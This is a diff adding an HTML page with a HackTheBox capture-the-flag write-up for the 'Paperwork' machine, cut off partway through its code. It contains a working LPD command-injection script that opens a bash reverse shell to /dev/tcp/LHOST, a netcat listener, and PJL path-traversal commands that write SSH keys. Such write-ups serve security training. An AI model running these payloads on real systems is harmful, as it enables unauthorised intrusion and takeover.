@@ -1,0 +1,801 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#050807">
+<title>PAPERWORK · HTB WRITEUP — C1PH3R5T0RM</title>
+<meta name="description" content="HTB Paperwork (Linux/Easy) — LPD J-field command injection → HP JetDirect PJL path traversal → SCM_RIGHTS file-descriptor leak. Full kill-chain writeup by C1PH3R5T0RM.">
+<meta property="og:title" content="PAPERWORK · HTB WRITEUP — C1PH3R5T0RM">
+<meta property="og:description" content="lp → archivist → root. LPD command injection, PJL traversal, and a root daemon that hands out its own secrets via SCM_RIGHTS.">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://app.hackthebox.com/machines/Paperwork">
+<meta property="og:site_name" content="C1PH3R5T0RM // WRITEUPS">
+<meta name="twitter:card" content="summary">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='12' fill='%23050807'/%3E%3Ctext x='9' y='43' font-family='monospace' font-size='26' fill='%2339ff14'%3E%26gt;_%3C/text%3E%3C/svg%3E">
+<style>
+:root{--bg:#050807;--panel:#0a0f0d;--line:#142019;--txt:#c8d6cf;--dim:#6b7f75;
+--cyan:#00e5ff;--green:#39ff14;--amber:#ffb300;--magenta:#ff2bd6;--red:#ff3b3b;--gold:#ffd700;
+--mono:ui-monospace,'Cascadia Code','JetBrains Mono',Menlo,Consolas,'Liberation Mono',monospace}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--txt);font-family:var(--mono);font-size:15px;line-height:1.6;overflow-x:hidden}
+::selection{background:var(--green);color:#000}
+a{color:var(--cyan);text-decoration:none}
+.skip{position:fixed;top:-48px;left:8px;z-index:100;background:var(--green);color:#000;padding:8px 12px;border-radius:6px;font-weight:700;transition:top .2s}
+.skip:focus{top:8px}
+/* ---- CRT stack ---- */
+#rain{position:fixed;inset:0;z-index:0;opacity:.5}
+.aurora{position:fixed;inset:-20%;z-index:1;pointer-events:none;
+background:radial-gradient(40% 35% at 20% 25%,rgba(0,229,255,.10),transparent 70%),
+radial-gradient(45% 40% at 80% 70%,rgba(255,43,214,.08),transparent 70%),
+radial-gradient(35% 30% at 60% 20%,rgba(57,255,20,.07),transparent 70%);
+animation:aur 26s ease-in-out infinite alternate}
+@keyframes aur{to{transform:translate(3%,-2%) rotate(2deg)}}
+.grain{position:fixed;inset:0;z-index:2;pointer-events:none;opacity:.07;
+background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='120' height='120'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='2'/%3E%3C/filter%3E%3Crect width='120' height='120' filter='url(%23n)' opacity='0.55'/%3E%3C/svg%3E")}
+.vignette{position:fixed;inset:0;z-index:3;pointer-events:none;
+background:radial-gradient(ellipse at center,transparent 55%,rgba(0,0,0,.78))}
+.scanlines{position:fixed;inset:0;z-index:4;pointer-events:none;
+background:repeating-linear-gradient(0deg,rgba(0,0,0,.22) 0 1px,transparent 1px 3px)}
+body.no-scan .scanlines{display:none}
+.flick{position:fixed;inset:0;z-index:5;pointer-events:none;background:#9fff9f;opacity:0;animation:flick 6s infinite}
+@keyframes flick{0%,96.9%,100%{opacity:0}97.5%{opacity:.025}98%{opacity:0}98.6%{opacity:.045}99%{opacity:0}}
+body.no-flick .flick{display:none}
+body:not(.no-glow) h1,body:not(.no-glow) h2,body:not(.no-glow) .brand,body:not(.no-glow) .hex{text-shadow:0 0 8px currentColor,0 0 26px rgba(57,255,20,.2)}
+/* ---- chrome ---- */
+#prog{position:fixed;top:0;left:0;height:3px;width:0;z-index:90;
+background:linear-gradient(90deg,var(--cyan),var(--green),var(--magenta),var(--gold))}
+nav.top{position:fixed;top:0;left:0;right:0;z-index:50;display:flex;align-items:center;gap:16px;
+height:56px;padding:0 16px;background:rgba(5,8,7,.88);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+.brand{color:var(--green);font-weight:700;letter-spacing:2px;white-space:nowrap}
+.brand::before{content:">_ ";color:var(--dim)}
+.navlinks{display:flex;gap:14px;overflow-x:auto;white-space:nowrap;flex:1;scrollbar-width:none}
+.navlinks::-webkit-scrollbar{display:none}
+.navlinks a{color:var(--dim);font-size:12px;letter-spacing:1px;padding:4px 2px;border-bottom:2px solid transparent}
+.navlinks a.active{color:var(--green);border-bottom-color:var(--green)}
+.navbtn{background:none;border:1px solid var(--green);color:var(--green);font-family:var(--mono);
+font-size:11px;letter-spacing:1px;padding:6px 10px;border-radius:6px;cursor:pointer;white-space:nowrap}
+.navbtn:hover{background:rgba(57,255,20,.12)}
+aside.rail{position:fixed;left:18px;top:50%;transform:translateY(-50%);z-index:40;display:flex;flex-direction:column;gap:6px}
+aside.rail a{color:var(--dim);font-size:11px;letter-spacing:1px;padding:3px 8px;border-left:2px solid var(--line)}
+aside.rail a b{color:var(--cyan);font-weight:700;margin-right:6px}
+aside.rail a.active{color:var(--green);border-left-color:var(--green)}
+aside.rail a.active b{color:var(--green)}
+/* ---- layout ---- */
+.wrap{position:relative;z-index:10;max-width:920px;margin:0 auto;padding:0 20px}
+header.hero{padding:110px 0 10px;text-align:center}
+pre.ascii{color:var(--green);font-size:clamp(5px,1.15vw,11px);line-height:1.15;overflow-x:auto;margin:0 0 10px;text-shadow:0 0 12px rgba(57,255,20,.5)}
+h1.glitch{position:relative;display:inline-block;font-size:clamp(2rem,6vw,3.6rem);letter-spacing:6px;color:#eaffea;margin:6px 0}
+.glitch::before,.glitch::after{content:attr(data-text);position:absolute;inset:0;opacity:.8;pointer-events:none}
+.glitch::before{color:var(--magenta);transform:translate(-2px,-1px);animation:gl1 2.4s infinite steps(2,end)}
+.glitch::after{color:var(--cyan);transform:translate(2px,1px);animation:gl2 3.1s infinite steps(2,end)}
+@keyframes gl1{0%,92%{clip-path:inset(0 0 82% 0)}94%{clip-path:inset(30% 0 40% 0)}96%{clip-path:inset(60% 0 5% 0)}98%{clip-path:inset(10% 0 65% 0)}100%{clip-path:inset(0 0 82% 0)}}
+@keyframes gl2{0%,90%{clip-path:inset(70% 0 0 0)}93%{clip-path:inset(15% 0 60% 0)}95%{clip-path:inset(45% 0 20% 0)}97%{clip-path:inset(5% 0 80% 0)}100%{clip-path:inset(70% 0 0 0)}}
+.pills{display:flex;flex-wrap:wrap;gap:8px;justify-content:center;margin:10px 0}
+.pill{font-size:11px;letter-spacing:1px;padding:3px 10px;border:1px solid var(--amber);color:var(--amber);border-radius:99px}
+.pill.g{border-color:var(--green);color:var(--green)}
+.pill.c{border-color:var(--cyan);color:var(--cyan)}
+.twline{color:var(--dim);font-size:13px;letter-spacing:2px;min-height:24px}
+.tw{color:var(--cyan);border-right:2px solid var(--green);padding-right:3px;animation:caret 1s steps(1) infinite}
+@keyframes caret{50%{border-right-color:transparent}}
+.chainline{color:var(--dim);font-size:12px;margin:14px 0 4px;letter-spacing:1px}
+.chainline b{color:var(--green)}
+.meterbox{max-width:560px;margin:18px auto 0;text-align:left}
+.meterbox small{color:var(--dim);letter-spacing:2px;font-size:10px}
+.meter{height:14px;border:1px solid #1d3328;background:#070c0a;border-radius:7px;overflow:hidden;margin-top:4px}
+.meter i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--cyan),var(--green),var(--gold));transition:width .25s}
+.meter i.rooted{background:linear-gradient(90deg,var(--gold),var(--red))}
+#mstat{color:var(--green);font-size:11px;letter-spacing:2px}
+/* ---- sections ---- */
+section{margin:56px auto;padding:24px;background:rgba(10,15,13,.78);border:1px solid var(--line);
+border-left:4px solid var(--ph,var(--green));border-radius:10px;scroll-margin-top:76px}
+.shead{display:flex;align-items:center;gap:12px;flex-wrap:wrap;margin-bottom:8px}
+.hex{color:var(--ph);border:1px solid var(--ph);padding:3px 10px;font-weight:700;letter-spacing:2px;border-radius:6px;font-size:13px}
+h2{color:var(--ph);font-size:1.25rem;letter-spacing:2px;margin:0}
+section p{margin:10px 0}
+section p code,li code,td code{background:#0d1a12;color:#9fe8b0;padding:1px 6px;border-radius:4px;font-size:.9em}
+/* ---- terminals ---- */
+.term,.codeblock{--acc:var(--green);border:1px solid #1a2a22;border-radius:8px;overflow:hidden;margin:16px 0;background:#070c0a}
+.term.kali,.codeblock.kali{--acc:var(--magenta)}
+.term.target,.codeblock.target{--acc:var(--green)}
+.term.web,.codeblock.web{--acc:var(--cyan)}
+.tbar{display:flex;align-items:center;gap:10px;padding:8px 10px;background:#0d1512;border-bottom:1px solid var(--acc);flex-wrap:wrap}
+.dots{display:flex;gap:6px}
+.dots i{width:10px;height:10px;border-radius:50%}
+.dots i:nth-child(1){background:#ff5f56}.dots i:nth-child(2){background:#ffbd2e}.dots i:nth-child(3){background:#27c93f}
+.ttitle{color:var(--dim);font-size:11px;letter-spacing:1px}
+.badge{margin-left:auto;color:var(--acc);border:1px solid var(--acc);font-size:10px;letter-spacing:1px;padding:2px 8px;border-radius:4px;white-space:nowrap}
+.tbody{padding:8px 0}
+.cmd{display:flex;gap:8px;align-items:flex-start;padding:4px 10px}
+.prompt{color:var(--acc);font-weight:700;user-select:none}
+.cmd code{white-space:pre-wrap;word-break:break-all;flex:1;color:#e8f6ee;font-size:13px}
+.out{padding:2px 10px 8px 30px;color:var(--dim);white-space:pre-wrap;font-size:12.5px}
+.copy,.copyall,.dlpy{background:none;border:1px solid #2a3f33;color:var(--dim);font-family:var(--mono);
+font-size:10px;letter-spacing:1px;padding:3px 8px;border-radius:4px;cursor:pointer;white-space:nowrap}
+.copy:hover,.copyall:hover,.dlpy:hover{border-color:var(--acc);color:var(--acc)}
+.copy.ok,.copyall.ok{border-color:var(--green);color:var(--green)}
+.copy.bad,.copyall.bad{border-color:var(--red);color:var(--red)}
+.cbtns{display:flex;gap:6px;margin-left:auto}
+.cbtns+.badge{margin-left:0}
+.codeblock pre{margin:0;padding:14px;overflow-x:auto;background:#070c0a;color:#d9ffe0;font-size:13px;line-height:1.55}
+/* ---- callouts ---- */
+.why,.gotcha,.scope{padding:12px 14px;margin:14px 0;border-radius:8px;font-size:14px}
+.why{border-left:3px solid var(--cyan);background:rgba(0,229,255,.06)}
+.why b{color:var(--cyan);letter-spacing:2px;font-size:11px}
+.gotcha{border-left:3px solid var(--amber);background:rgba(255,179,0,.07)}
+.gotcha b{color:var(--amber);letter-spacing:2px;font-size:11px}
+.scope{border-left:3px solid var(--green);background:rgba(57,255,20,.06)}
+.scope b{color:var(--green);letter-spacing:2px;font-size:11px}
+.flag{background:#fff;color:#0a0a0a;padding:2px 10px;border-radius:4px;font-weight:700;letter-spacing:1px}
+.rednote{color:var(--dim);font-size:12px;font-style:italic}
+/* ---- debug / takeaways / intel ---- */
+.err{border:1px solid #241012;border-left:4px solid var(--red);background:rgba(255,59,59,.05);padding:14px;border-radius:8px;margin:14px 0}
+.eid{color:var(--gold);font-weight:700;letter-spacing:2px}
+.err code.str{display:block;background:#120808;color:#ff8080;padding:8px 10px;margin:8px 0;border-radius:6px;white-space:pre-wrap;font-size:12.5px}
+.fix{font-size:14px}.fix b{color:var(--green)}
+ol.take{list-style:none;counter-reset:tk;padding:0;margin:14px 0}
+ol.take li{counter-increment:tk;position:relative;padding:10px 12px 10px 62px;border:1px solid #1c2a1f;margin:10px 0;border-radius:8px;background:rgba(255,215,0,.03);font-size:14px}
+ol.take li::before{content:"0x0" counter(tk);position:absolute;left:14px;top:10px;color:var(--gold);font-weight:700}
+table.intel{width:100%;border-collapse:collapse;font-size:13px;margin:14px 0}
+table.intel th,table.intel td{border:1px solid #1b2a22;padding:8px;text-align:left}
+table.intel th{color:var(--cyan);letter-spacing:1px;font-size:11px}
+/* ---- footer / widgets ---- */
+footer{position:relative;z-index:10;text-align:center;padding:40px 20px 120px;border-top:1px solid var(--line);margin-top:60px}
+footer pre.ascii{font-size:10px;display:inline-block;text-align:left}
+.credit{color:var(--green);letter-spacing:2px;font-size:13px;margin:12px 0 4px}
+.signoff{color:var(--dim);letter-spacing:3px;font-size:12px}
+.fx{position:fixed;left:16px;bottom:16px;z-index:70;font-size:11px}
+.fx button{background:rgba(5,8,7,.9);border:1px solid var(--green);color:var(--green);font-family:var(--mono);
+letter-spacing:1px;padding:7px 10px;border-radius:6px;cursor:pointer;font-size:11px}
+#fxPanel{background:rgba(5,8,7,.95);border:1px solid var(--green);border-radius:8px;padding:12px;margin-bottom:8px;width:230px;display:flex;flex-direction:column;gap:8px}
+#fxPanel label{display:flex;justify-content:space-between;align-items:center;gap:8px;color:var(--dim);letter-spacing:1px}
+#fxPanel input[type=range]{width:110px;accent-color:var(--green)}
+#fxPanel input[type=checkbox]{accent-color:var(--green)}
+#btt{position:fixed;right:16px;bottom:16px;z-index:60;background:rgba(5,8,7,.9);border:1px solid var(--cyan);
+color:var(--cyan);font-family:var(--mono);padding:8px 12px;border-radius:6px;cursor:pointer;opacity:0;pointer-events:none;transition:opacity .3s}
+#btt.show{opacity:1;pointer-events:auto}
+.reveal{opacity:0;transform:translateY(24px);transition:opacity .6s,transform .6s}
+.reveal.in{opacity:1;transform:none}
+@media(max-width:1200px){aside.rail{display:none}}
+@media(max-width:640px){.prompt{display:none}.out{padding-left:10px}.brand{font-size:12px}section{padding:16px}.fx{left:8px;bottom:8px}#fxPanel{width:200px}}
+@media(prefers-reduced-motion:reduce){
+html{scroll-behavior:auto}
+.aurora,.flick,.tw,.glitch::before,.glitch::after{animation:none}
+.glitch::before,.glitch::after{display:none}
+.reveal{opacity:1;transform:none;transition:none}
+.meter i{transition:none}}
+</style>
+</head>
+<body>
+<a class="skip" href="#content">SKIP TO CONTENT</a>
+<div id="prog"></div>
+<canvas id="rain" aria-hidden="true"></canvas>
+<div class="aurora" aria-hidden="true"></div>
+<div class="grain" aria-hidden="true"></div>
+<div class="vignette" aria-hidden="true"></div>
+<div class="scanlines" aria-hidden="true"></div>
+<div class="flick" aria-hidden="true"></div>
+
+<nav class="top" aria-label="Primary">
+  <span class="brand">C1PH3R5T0RM</span>
+  <div class="navlinks">
+    <a data-spy href="#s01">0x01 RECON</a>
+    <a data-spy href="#s02">0x02 INJECT</a>
+    <a data-spy href="#s03">0x03 USER</a>
+    <a data-spy href="#s04">0x04 FD-LEAK</a>
+    <a data-spy href="#s05">0x05 ROOT</a>
+    <a data-spy href="#sE7">0xE7 DEBUG</a>
+    <a data-spy href="#sOP">0xOP OPSEC</a>
+    <a data-spy href="#sFF">0xFF INTEL</a>
+  </div>
+  <button class="navbtn" id="dlHtml" title="Download this page for offline use">⬇ HTML</button>
+</nav>
+
+<aside class="rail" aria-label="Kill-chain index">
+  <a data-spy href="#s00"><b>0x00</b>WIRE UP</a>
+  <a data-spy href="#s01"><b>0x01</b>RECON</a>
+  <a data-spy href="#s02"><b>0x02</b>LPD INJECT</a>
+  <a data-spy href="#s03"><b>0x03</b>PJL TRAV</a>
+  <a data-spy href="#s04"><b>0x04</b>FD LEAK</a>
+  <a data-spy href="#s05"><b>0x05</b>ROOT</a>
+  <a data-spy href="#sE7"><b>0xE7</b>DEBUG</a>
+  <a data-spy href="#sOP"><b>0xOP</b>OPSEC</a>
+  <a data-spy href="#sFF"><b>0xFF</b>INTEL</a>
+</aside>
+
+<div class="wrap">
+<header class="hero">
+<pre class="ascii" aria-hidden="true">
+██████╗  █████╗ ██████╗ ███████╗██████╗ ██╗    ██╗ ██████╗ ██████╗ ██╗  ██╗
+██╔══██╗██╔══██╗██╔══██╗██╔════╝██╔══██╗██║    ██║██╔═══██╗██╔══██╗██║ ██╔╝
+██████╔╝███████║██████╔╝█████╗  ██████╔╝██║ █╗ ██║██║   ██║██████╔╝█████╔╝
+██╔═══╝ ██╔══██║██╔═══╝ ██╔══╝  ██╔══██╗██║███╗██║██║   ██║██╔══██╗██╔═██╗
+██║     ██║  ██║██║     ███████╗██║  ██║╚███╔███╔╝╚██████╔╝██║  ██║██║  ██╗
+╚═╝     ╚═╝  ╚═╝╚═╝     ╚══════╝╚═╝  ╚═╝ ╚══╝╚══╝  ╚═════╝ ╚═╝  ╚═╝╚═╝  ╚═╝
+</pre>
+<h1 class="glitch" data-text="PAPERWORK">PAPERWORK</h1>
+<div class="pills">
+  <span class="pill g">HACKTHEBOX</span><span class="pill g">LINUX</span><span class="pill g">EASY</span>
+  <span class="pill">★ 4.1 (383)</span><span class="pill c">585 XP</span><span class="pill c">NO CVE — CUSTOM CODE</span>
+</div>
+<div class="twline">VECTOR // <span class="tw" id="tw"></span></div>
+<p class="chainline">LPD:1515 ──▶ <b>lp</b> ──▶ PJL:9100 ──▶ <b>archivist</b> ──▶ SCM_RIGHTS ──▶ <b>root</b></p>
+<div class="meterbox">
+  <small>PWN METER // SCROLL TO ROOT</small>
+  <div class="meter"><i id="mfill"></i></div>
+  <span id="mstat">WIRE UP</span>
+</div>
+</header>
+
+<main id="content">
+
+<!-- ============ 0x00 ============ -->
+<section id="s00" class="reveal" style="--ph:var(--cyan)">
+  <div class="shead"><span class="hex">0x00</span><h2>WIRE UP</h2></div>
+  <p>Spawn the instance, confirm the tunnel, bind the vhost. Target for this run: <code>10.129.248.117</code> (ephemeral — yours will differ). Everything below was dry-run against a mock of the leaked source before live fire.</p>
+  <div class="term kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">wireup — zsh</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>export TARGET=10.129.248.117</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>export LHOST=$(ip -4 addr show tun0 | grep -oP '(?&lt;=inet\s)\d+(\.\d+){3}')</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>ping -c 2 -W 2 $TARGET</code><button class="copy">COPY</button></div>
+      <div class="out">64 bytes from 10.129.248.117: icmp_seq=1 ttl=63 time=41.2 ms   ← Linux, tunnel alive</div>
+      <div class="cmd"><span class="prompt">$</span><code>echo "$TARGET paperwork.htb" | sudo tee -a /etc/hosts</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>mkdir -p ~/htb/paperwork/scans &amp;&amp; cd ~/htb/paperwork</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="why"><b>WHY IT WORKS</b><br>HTTP 301s to <code>paperwork.htb</code> — without the hosts entry you stare at an nginx redirect loop and miss the Intake Portal entirely. TTL ≈ 63 confirms Linux one hop away.</div>
+</section>
+
+<!-- ============ 0x01 ============ -->
+<section id="s01" class="reveal" style="--ph:var(--green)">
+  <div class="shead"><span class="hex">0x01</span><h2>RECON</h2></div>
+  <p>Full TCP sweep, then focused scripting. Three doors: SSH, the portal, and a custom RFC 1179-compatible print daemon on <code>1515</code>.</p>
+  <div class="term kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">nmap — zsh</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>sudo nmap -Pn -n --min-rate 1000 -T4 -p- $TARGET -oN scans/full.nmap</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>sudo nmap -Pn -n -sCV --version-all -p22,80,1515 $TARGET -oN scans/script.nmap</code><button class="copy">COPY</button></div>
+      <div class="out">PORT     STATE SERVICE
+22/tcp   open  ssh      OpenSSH (protocol 2.0)
+80/tcp   open  http     nginx — 301 → http://paperwork.htb/
+1515/tcp open  ...      custom LPD (RFC 1179 print daemon)   # output trimmed</div>
+    </div>
+  </div>
+  <p>The Intake Portal <em>hands you the source</em> — a ZIP with the print processor. That download is the intended recon; dirbusting is a dead end.</p>
+  <div class="term kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">loot the source — zsh</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>curl -s http://paperwork.htb/ | grep -Ei 'href|download'</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>curl -s http://paperwork.htb/download/archive -o processor.zip</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>unzip -o processor.zip -d processor/</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>grep -rn "shell=True" processor/</code><button class="copy">COPY</button></div>
+      <div class="out">processor/server.py:  subprocess.Popen(f"echo 'Archive: {job_name}' &gt;&gt; /tmp/archive.log", shell=True)</div>
+    </div>
+  </div>
+  <div class="codeblock kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">server.py — the sink</span><div class="cbtns"><button class="copyall">COPY ALL</button></div><span class="badge">ATTACK BOX</span></div>
+<pre><code>for line in decoded_content.split("\n"):
+    if line.startswith("J"):
+        job_name = line[1:]          # attacker-controlled, straight off the wire
+        break
+
+subprocess.Popen(f"echo 'Archive: {job_name}' &gt;&gt; /tmp/archive.log", shell=True)</code></pre>
+  </div>
+  <div class="why"><b>WHY IT WORKS</b><br>The <code>J</code> field of an LPD control file is the job name. It flows unsanitized into an f-string executed by <code>/bin/sh</code>. Obscure protocol, oldest bug in the book.</div>
+  <div class="gotcha"><b>⚠ GOTCHA</b><br>Plaintext to 1515 does nothing — the daemon expects RFC 1179 framing. Also check the source for an advertised queue name; this build accepted the empty queue (<code>\x02\n</code>).</div>
+</section>
+
+<!-- ============ 0x02 ============ -->
+<section id="s02" class="reveal" style="--ph:var(--amber)">
+  <div class="shead"><span class="hex">0x02</span><h2>LPD INJECTION — FOOTHOLD</h2><span class="pill">CWE-78</span></div>
+  <p>Break out of the single-quoted <code>echo</code>, run a bash reverse shell, re-open the quote so the trailing log syntax stays valid. Three ACKs of <code>0x00</code> and we're <code>lp</code>.</p>
+  <div class="term kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">listener — terminal 1</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>nc -nvlp 4444</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="codeblock kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">lpd_pwn.py</span><div class="cbtns"><button class="copyall">COPY ALL</button><button class="dlpy" data-file="lpd_pwn.py">⬇ .PY</button></div><span class="badge">ATTACK BOX</span></div>
+<pre><code>#!/usr/bin/env python3
+# lpd_pwn.py -- LPD J-field command injection (RFC 1179 framing)
+# usage: python3 lpd_pwn.py &lt;LHOST&gt; [LPORT]
+import socket, sys
+
+TARGET = "10.129.248.117"          # ephemeral HTB instance
+PORT   = 1515
+LHOST  = sys.argv[1]
+LPORT  = int(sys.argv[2]) if len(sys.argv) &gt; 2 else 4444
+
+cmd = f"bash -c 'bash -i &gt;&amp; /dev/tcp/{LHOST}/{LPORT} 0&gt;&amp;1'"
+cf  = f"Jtest'; {cmd} ; echo '\nHattacker\n".encode()
+
+s = socket.create_connection((TARGET, PORT))
+s.sendall(b"\x02\n")                             # 1. receive-job (empty queue)
+print("q ACK:", s.recv(64))
+s.sendall(f"\x02{len(cf)} cfA001\n".encode())    # 2. receive control file
+print("h ACK:", s.recv(64))
+s.sendall(cf)                                    # 3. malicious control file
+print("f ACK:", s.recv(64))                      # shell lands on the listener
+s.close()
+# if ACKs stall, append a data file:
+# s.sendall(b"\x034 dfA001\n"); s.recv(64); s.sendall(b"junk"); s.sendall(b"\x00")</code></pre>
+  </div>
+  <div class="term kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">fire — terminal 2</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>python3 lpd_pwn.py $LHOST</code><button class="copy">COPY</button></div>
+      <div class="out">q ACK: b'\x00'
+h ACK: b'\x00'
+f ACK: b'\x00'   ← callback hits the listener</div>
+    </div>
+  </div>
+  <p>What actually executes on the box:</p>
+  <div class="codeblock kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">the injected shell line</span><div class="cbtns"><button class="copyall">COPY ALL</button></div><span class="badge">ATTACK BOX</span></div>
+<pre><code>echo 'Archive: test'; bash -c 'bash -i &gt;&amp; /dev/tcp/LHOST/4444 0&gt;&amp;1' ; echo '' &gt;&gt; /tmp/archive.log</code></pre>
+  </div>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">shell as lp — PTY upgrade</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>python3 -c 'import pty;pty.spawn("/bin/bash")'</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>stty raw -echo; fg</code><button class="copy">COPY</button></div>
+      <div class="out">(Ctrl+Z before stty, then Enter twice)</div>
+      <div class="cmd"><span class="prompt">$</span><code>export TERM=xterm</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>id</code><button class="copy">COPY</button></div>
+      <div class="out">uid=4(lp) gid=7(lp) groups=7(lp)</div>
+    </div>
+  </div>
+  <div class="why"><b>WHY IT WORKS</b><br><code>test'</code> closes the quote, <code>;</code> chains our command, the trailing <code>echo '</code> re-opens a quote that the server's own <code>' &gt;&gt; log</code> closes. Syntax stays valid, shell stays quiet, callback fires. Framing verified against a mock server pre-run: all ACKs <code>0x00</code>, log shows only <code>Archive: test</code>.</div>
+  <div class="gotcha"><b>⚠ GOTCHA</b><br>No callback? 90% of the time it's framing or LHOST. Never paste plaintext at 1515, and make sure <code>$LHOST</code> is the <code>tun0</code> address, not your LAN IP.</div>
+</section>
+
+<!-- ============ 0x03 ============ -->
+<section id="s03" class="reveal" style="--ph:var(--magenta)">
+  <div class="shead"><span class="hex">0x03</span><h2>PJL TRAVERSAL — archivist</h2><span class="pill">CWE-22</span></div>
+  <p>Local-only listener on <code>127.0.0.1:9100</code> — HP JetDirect speaking PJL, running as <code>archivist</code>. It happily hands over its own source, and the source hands over the bug.</p>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">enumerate + fingerprint — as lp</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>ss -lntup</code><button class="copy">COPY</button></div>
+      <div class="out">tcp LISTEN 127.0.0.1:9100   ← not exposed externally</div>
+      <div class="cmd"><span class="prompt">$</span><code>printf '@PJL INFO ID\r\n' | nc 127.0.0.1 9100</code><button class="copy">COPY</button></div>
+      <div class="out">HP LASERJET 4ML</div>
+      <div class="cmd"><span class="prompt">$</span><code>printf '@PJL FSDIRLIST NAME="0:"\r\n' | nc 127.0.0.1 9100</code><button class="copy">COPY</button></div>
+      <div class="out">jetdirect.py  SIZE=5119
+logs/</div>
+      <div class="cmd"><span class="prompt">$</span><code>printf '@PJL FSUPLOAD NAME="0:jetdirect.py"\r\n' | nc 127.0.0.1 9100</code><button class="copy">COPY</button></div>
+      <div class="out">(daemon source — read it)</div>
+    </div>
+  </div>
+  <div class="codeblock target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">jetdirect.py — _translate()</span><div class="cbtns"><button class="copyall">COPY ALL</button></div><span class="badge">TARGET</span></div>
+<pre><code>def _translate(self, path):
+    clean = path.replace("0:", "").replace("\\", "/").lstrip("/")
+    return os.path.normpath(os.path.join(self._root, clean))   # no containment check
+
+# "0:/../.ssh/authorized_keys"
+#   → strip "0:"        "/../.ssh/authorized_keys"
+#   → lstrip("/")       "../.ssh/authorized_keys"
+#   → join(root)        "/home/archivist/printer/../.ssh/authorized_keys"
+#   → normpath()        "/home/archivist/.ssh/authorized_keys"   ← escaped</code></pre>
+  </div>
+  <div class="why"><b>WHY IT WORKS</b><br><code>normpath()</code> collapses <code>..</code> but never checks the result stays under <code>self._root</code>. Cleanup is not confinement. Every PJL filesystem verb — read <em>and</em> write — rides the same translator, so <code>FSDOWNLOAD</code> becomes an arbitrary-file-write as <code>archivist</code>. The write handler even <code>makedirs()</code> the <code>.ssh/</code> for us.</div>
+  <div class="term kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">keygen + serve — Kali</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>ssh-keygen -t rsa -b 4096 -f ./pwn_key -N ""</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>python3 -m http.server 8000</code><button class="copy">COPY</button></div>
+      <div class="out">(serve the dir holding pwn_key.pub + exploit_user.py + root.py)</div>
+    </div>
+  </div>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">pull + probe — as lp</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>wget http://LHOST:8000/pwn_key.pub -O /tmp/pwn_key.pub</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>wget http://LHOST:8000/exploit_user.py -O /tmp/exploit_user.py</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>printf '@PJL FSUPLOAD NAME="0:/../.ssh/authorized_keys"\r\n' | nc 127.0.0.1 9100</code><button class="copy">COPY</button></div>
+      <div class="out">FILEERROR — no existing keys. If keys DID exist: save the returned key lines to /tmp/ak_backup first (the exploit preserves them).</div>
+    </div>
+  </div>
+  <div class="codeblock target">
